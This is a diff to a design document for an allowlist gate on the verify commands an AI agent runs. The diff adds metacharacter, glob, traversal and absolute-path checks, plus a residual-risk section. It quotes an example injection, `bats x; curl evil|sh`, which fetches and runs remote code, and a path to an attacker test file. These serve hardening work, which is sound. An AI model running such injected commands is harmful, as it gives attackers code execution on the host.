@@ -40,23 +40,44 @@ carries the declaration beside the protected paths:
 
 ```json
 {
-  "protected": ["home/**", "scripts/**", ".github/**"],
-  "verify_allowlist": ["bats ", "shellcheck ", "bash scripts/validate-config.sh"]
+  "protected": ["home/**", "scripts/**", ".github/**", ".claude/gate.json"],
+  "verify_allowlist": ["bats", "shellcheck", "bash scripts/validate-config.sh"]
 }
 ```
 
-Each entry is an **exact command prefix**. The check, run per item before it is
-claimed:
+**Entry invariant: no trailing space.** An entry is a whole `argv[0]`-or-more
+prefix, and the matcher supplies the separating space itself. `"bats "` (with a
+trailing space) makes the matcher look for `"bats  "` — two spaces — so it
+matches nothing and blocks every item. That fails closed, which is safe, but a
+documented example that silently blocks everything teaches operators to loosen
+the mechanism until it stops "misbehaving", which is not.
+
+The check, run per item before it is claimed:
 
 ```sh
 vc="$(jq -r '.verify_command' <<<"$item_json")"
 
-# 1. no shell metacharacters — a prefix match alone cannot stop `bats x; curl evil|sh`
+# 1. no shell metacharacters, newlines, or glob characters. A prefix match alone
+#    cannot stop `bats x; curl evil|sh`, and a glob defers the choice of what
+#    runs to whatever happens to be on disk at expansion time.
 case "$vc" in
-  *[\;\&\|\`\$\(\)\<\>]*|*$'\n'*) echo "BLOCKED: metacharacter in verify_command"; continue ;;
+  *[\;\&\|\`\$\(\)\<\>\*\?\[]*|*$'\n'*)
+    echo "BLOCKED: metacharacter, glob or newline in verify_command"; continue ;;
 esac
 
-# 2. must start with a declared prefix (exact, or prefix followed by a space —
+# 2. every path-shaped argument stays inside the worktree. `bats ../../etc/x` and
+#    `bats /tmp/attacker.bats` are both well-formed and both out of scope.
+for arg in $vc; do
+  case "$arg" in
+    -*) continue ;;                       # a flag, not a path
+    */*|*.*)                              # path-shaped
+      case "$arg" in *..*) echo "BLOCKED: '..' in verify_command"; continue 2 ;; esac
+      case "$arg" in /*) echo "BLOCKED: absolute path in verify_command"; continue 2 ;; esac
+      ;;
+  esac
+done
+
+# 3. must start with a declared prefix (exact, or prefix followed by a space —
 #    so a prefix of "bats" cannot authorize "batsmalicious")
 allow=0
 while IFS= read -r p; do
@@ -69,6 +90,22 @@ done < <(jq -r '.verify_allowlist[]? | select(type == "string")' .claude/gate.js
 **No `verify_allowlist` key, or no match ⇒ the item is BLOCKED, not run.** Fail
 closed: the absence of a declaration is not permission. Blocked items are
 reported at the end of the batch so the operator can approve them interactively.
+
+Steps 1 and 2 apply in **both** modes. Headless they are absolute. Interactively
+the operator may override an individual item, but only by saying so explicitly
+at the §1 gate — never silently, and never as a blanket "approve all".
+
+### What the allowlist does not buy you
+
+Be honest about the residual: an allowlist **bounds the interpreter, not the
+code it runs**. `bats tests/` and `bats tests/attacker.bats` are the same prefix,
+and a test file is arbitrary code. The constraints above remove the cheap
+escapes — shell metacharacters, globs, traversal, absolute paths — so a headless
+drain can only run *this repo's* test interpreter over *this repo's* files. That
+is a meaningful bound, not a sandbox. **An untrusted item that adds files to the
+repo and then runs them is still in scope for review** — which is why step 2e
+reviews the diff independently, and why `--auto` is for backlogs the operator
+has pre-authorized, not for arbitrary inbound items.
 
 ## Drain → specialist: the `handoff` block
 
